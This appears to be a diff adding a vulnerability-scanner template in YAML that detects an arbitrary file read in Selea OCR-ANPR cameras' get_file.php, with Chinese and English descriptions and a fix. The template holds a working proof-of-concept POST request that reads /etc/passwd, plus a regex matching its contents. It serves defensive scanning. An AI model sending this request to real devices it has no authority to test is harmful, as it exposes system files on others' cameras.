@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-selea-getfile-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/cgi-bin/get_file.php"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "name=test&files_list=/etc/passwd"
+    AdditionalParams: ''
+    Remark: "files_list 参数未过滤，直接读取系统文件"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: Selea摄像机
+Lang:
+  - php
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Selea OCR-ANPR摄像机 get_file.php 任意文件读取漏洞
+    Description: |
+      Selea OCR-ANPR 摄像机 /cgi-bin/get_file.php 的 files_list 参数未做路径校验，可读取系统任意文件。
+      判定依据：读取 /etc/passwd 时响应包含 root:x:0:0 格式记录。
+      已知边界：固件差异可能导致响应编码不同。
+    Solution: |
+      对 files_list 参数做白名单校验；升级固件。
+  en:
+    Name: Selea OCR-ANPR Camera get_file.php Arbitrary File Read
+    Description: |
+      The files_list parameter of get_file.php lacks validation. Detection: reading /etc/passwd returns a record like root:x:0:0.
+      Known limits: firmware variations may change encoding.
+    Solution: |
+      Whitelist the files_list parameter; update firmware.
